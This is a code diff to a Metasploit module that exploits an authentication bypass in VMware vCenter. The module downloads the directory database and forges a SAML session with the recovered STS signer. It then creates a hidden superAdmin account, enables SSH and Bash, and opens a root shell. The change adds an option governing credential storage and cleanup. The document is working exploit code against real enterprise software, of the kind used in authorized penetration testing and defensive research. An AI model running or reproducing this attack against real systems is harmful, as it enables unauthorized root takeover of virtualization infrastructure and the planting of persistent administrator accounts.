@@ -28,9 +28,10 @@ class MetasploitModule < Msf::Auxiliary
           administrator without its password. An encrypted GetState operation verifies the bypass. This module was
           verified against vCenter 8.0.2.00400; VMware fixes the 8.0 branch in 8.0 U3m.
           The SHELL action downloads the directory database, recovers its STS signer, and uses a forged SAML API session
-          to create a local administrator and enable SSH/Bash. With CreateSession enabled, the resulting root shell
-          retains cleanup of that account and the original access settings until exit. Otherwise, it prints and retains
-          the credentials for manual login without connecting to SSH.
+          to create a local administrator and enable SSH/Bash. CreateSession controls whether to open a root shell.
+          By default, the account and access settings are retained for manual use. DELETE_CREDS instead restores the
+          original access settings and removes the account when the shell closes or the run finishes, without saving
+          credentials to the credential database.
         },
         'Author' => [
           'Mandiant', # Vulnerability discovery and disclosure
@@ -56,7 +57,10 @@ class MetasploitModule < Msf::Auxiliary
         }
       )
     )
-    register_options([OptString.new('USERNAME', [true, 'Existing SSO administrator principal', 'administrator@vsphere.local'])])
+    register_options([
+      OptString.new('USERNAME', [true, 'Existing SSO administrator principal', 'administrator@vsphere.local']),
+      OptBool.new('DELETE_CREDS', [true, 'Delete the created account and restore SSH/Bash settings after use; skip credential database storage', false], conditions: ['ACTION', '==', 'SHELL'])
+    ])
     register_advanced_options([
       OptInt.new('MaxGuesses', [true, 'Maximum UUID candidates to query', 200_000]),
       OptEnum.new('UuidStep', [true, 'UUID tick step: 10 = microsecond, 1 = 100ns', '10', %w[10 1]]),
@@ -117,12 +121,14 @@ class MetasploitModule < Msf::Auxiliary
 
       # Record the validated principal without inventing a recovered password.
       # The ephemeral session key is retained in the JSON evidence above.
-      create_credential_and_login(
-        address: rhost, port: rport, protocol: 'tcp', service_name: 'vmdir', workspace_id: myworkspace_id,
-        origin_type: :service, module_fullname: fullname, username: datastore['USERNAME'],
-        status: Metasploit::Model::Login::Status::SUCCESSFUL, last_attempted_at: Time.now,
-        proof: "Passwordless SRP GetState: #{state}; evidence: #{path}"
-      )
+      unless datastore['DELETE_CREDS']
+        create_credential_and_login(
+          address: rhost, port: rport, protocol: 'tcp', service_name: 'vmdir', workspace_id: myworkspace_id,
+          origin_type: :service, module_fullname: fullname, username: datastore['USERNAME'],
+          status: Metasploit::Model::Login::Status::SUCCESSFUL, last_attempted_at: Time.now,
+          proof: "Passwordless SRP GetState: #{state}; evidence: #{path}"
+        )
+      end
 
       if action.name == 'SHELL'
         # The search associations are no longer needed. Release them before
@@ -162,6 +168,7 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def shell_session(login, key)
+    delete_creds = datastore['DELETE_CREDS']
     print_status('Downloading the directory database over the authenticated RPC association')
     database = download_database(login, key)
     credentials = vcenter_sts_credentials(database)
@@ -185,12 +192,6 @@ class MetasploitModule < Msf::Auxiliary
     end
 
     report_service(host: rhost, port: context[:port], proto: 'tcp', name: 'https', info: 'VMware vCenter REST API /rest/')
-    create_credential_and_login(
-      address: rhost, port: context[:port], protocol: 'tcp', service_name: 'https', workspace_id: myworkspace_id,
-      origin_type: :service, module_fullname: fullname, username: "vmware-api-session-id (#{context[:principal]})",
-      private_data: context[:session_id], private_type: :password, status: Metasploit::Model::Login::Status::SUCCESSFUL,
-      last_attempted_at: Time.now, proof: 'Authenticated appliance SSH/Bash settings reads'
-    )
 
     context[:account] = Faker::Internet.username(specifier: 16..20, separators: ['-']).tr('_', '-')[0, 30]
     context[:password] = "#{Rex::Text.rand_text_alpha_upper(4)}#{Rex::Text.rand_text_alpha_lower(4)}#{Rex::Text.rand_text_numeric(4)}!#{Rex::Text.rand_text_alphanumeric(12)}"
@@ -205,12 +206,14 @@ class MetasploitModule < Msf::Auxiliary
     context[:account_attempted] = true
     appliance_request(context, 'POST', account_path, data: { config: { password: context[:password], full_name: context[:full_name], roles: ['superAdmin'], enabled: true, password_expires: false } })
 
-    create_credential_and_login(
-      address: rhost, port: datastore['SshPort'], protocol: 'tcp', service_name: 'ssh', workspace_id: myworkspace_id,
-      origin_type: :service, module_fullname: fullname, username: context[:account], private_data: context[:password],
-      private_type: :password, status: Metasploit::Model::Login::Status::UNTRIED,
-      proof: 'Local superAdmin created through the appliance API'
-    )
+    unless delete_creds
+      create_credential_and_login(
+        address: rhost, port: datastore['SshPort'], protocol: 'tcp', service_name: 'ssh', workspace_id: myworkspace_id,
+        origin_type: :service, module_fullname: fullname, username: context[:account], private_data: context[:password],
+        private_type: :password, status: Metasploit::Model::Login::Status::UNTRIED,
+        proof: 'Local superAdmin created through the appliance API'
+      )
+    end
 
     unless context[:ssh_enabled]
       context[:ssh_attempted] = true
@@ -222,11 +225,11 @@ class MetasploitModule < Msf::Auxiliary
       appliance_request(context, 'PUT', %w[access shell], data: { config: { enabled: true, timeout: 600 } })
     end
 
-    unless datastore['CreateSession']
+    unless delete_creds
       print_good("Appliance SSH credentials: #{context[:account]}:#{context[:password]}")
       print_status('SSH and Bash access remain enabled; use the recovery details to restore settings and remove the account when finished')
-      return
     end
+    return unless datastore['CreateSession']
 
     ssh = retry_until_truthy(timeout: datastore['SSH_TIMEOUT']) do
       Net::SSH.start(context[:host], context[:account], ssh_client_defaults.merge(port: datastore['SshPort'], password: context[:password], auth_methods: ['password'], timeout: datastore['SSH_TIMEOUT']))
@@ -238,25 +241,27 @@ class MetasploitModule < Msf::Auxiliary
 
     result = vcenter_root_shell(ssh, username: context[:account], password: context[:password], timeout: datastore['SSH_TIMEOUT'])
     shell = result[:session]
-    shell.after_close = proc { restore_appliance(context) }
+    shell.after_close = proc { restore_appliance(context) } if delete_creds
     print_good("Root execution verified: #{result[:proof].strip}")
     report_service(host: context[:host], port: datastore['SshPort'], proto: 'tcp', name: 'ssh')
-    create_credential_and_login(
-      address: context[:host], port: datastore['SshPort'], protocol: 'tcp', service_name: 'ssh', workspace_id: myworkspace_id,
-      origin_type: :service, module_fullname: fullname, username: context[:account], private_data: context[:password], private_type: :password,
-      status: Metasploit::Model::Login::Status::SUCCESSFUL, last_attempted_at: Time.now, proof: result[:proof]
-    )
+    unless delete_creds
+      create_credential_and_login(
+        address: context[:host], port: datastore['SshPort'], protocol: 'tcp', service_name: 'ssh', workspace_id: myworkspace_id,
+        origin_type: :service, module_fullname: fullname, username: context[:account], private_data: context[:password], private_type: :password,
+        status: Metasploit::Model::Login::Status::SUCCESSFUL, last_attempted_at: Time.now, proof: result[:proof]
+      )
+    end
 
     registered = start_session(self, "Root SSH shell via #{context[:account]}", { 'USERNAME' => context[:account] }, false, shell.rstream, shell)
     fail_with(Failure::UnexpectedReply, 'Could not register the root shell') unless registered
 
     sockets.delete(ssh.transport.socket)
-    print_status('The temporary account and original SSH/Bash settings will be restored when this session closes')
+    print_status('The original SSH/Bash settings will be restored and the temporary account removed when this session closes') if delete_creds
     registered
   ensure
-    # CreateSession=false leaves the account and recovery details with the operator.
-    # With a session requested, restore partial setup unless the session owns it.
-    if datastore['CreateSession'] && !registered
+    # Always close an unregistered SSH connection. DELETE_CREDS controls account
+    # and access restoration independently of whether a session was requested.
+    unless registered
       if shell
         shell.cleanup
       else
@@ -266,9 +271,10 @@ class MetasploitModule < Msf::Auxiliary
           elog('Could not close the unregistered vCenter SSH connection', error: e)
           print_warning("Could not close the unregistered SSH connection: #{e.message}")
         end
-        restore_appliance(context) if context&.[](:account_attempted)
+        restore_appliance(context) if delete_creds && context&.[](:account_attempted)
       end
     end
+    # The API session is always logged out, so it is not a reusable credential.
     logout_appliance(context) if context&.[](:session_id)
   end
 
